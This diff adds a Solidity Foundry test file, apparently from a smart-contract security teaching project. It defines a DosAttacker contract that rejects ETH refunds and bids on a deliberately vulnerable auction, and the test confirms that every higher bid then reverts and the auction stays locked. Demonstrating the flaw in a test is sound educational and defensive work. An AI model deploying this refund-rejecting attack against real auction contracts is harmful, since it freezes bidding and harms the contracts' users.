@@ -1,0 +1,34 @@
+// SPDX-License-Identifier: MIT
+pragma solidity 0.8.24;
+
+import { EtherShieldTest } from "./helpers/EtherShieldTest.sol";
+import { VulnerableAuction } from "../src/vulnerable/VulnerableAuction.sol";
+
+// No receive() function: this contract rejects every ETH refund.
+contract DosAttacker {
+    function attack(VulnerableAuction auction) external payable {
+        auction.bid{ value: msg.value }();
+    }
+}
+
+contract AuctionTest is EtherShieldTest {
+    function test_Exploit_AttackerBlocksAllNewBids() public {
+        VulnerableAuction auction = new VulnerableAuction();
+
+        vm.prank(alice);
+        auction.bid{ value: 1 ether }();
+
+        DosAttacker dos = new DosAttacker();
+        vm.prank(attacker);
+        dos.attack{ value: 2 ether }(auction);
+
+        // Bob offers more, but the refund to the attacker fails.
+        vm.prank(bob);
+        vm.expectRevert(bytes("Refund failed"));
+        auction.bid{ value: 3 ether }();
+
+        assertEq(auction.highestBidder(), address(dos));
+        assertEq(auction.highestBid(), 2 ether);
+        assertEq(bob.balance, INITIAL_BALANCE);
+    }
+}
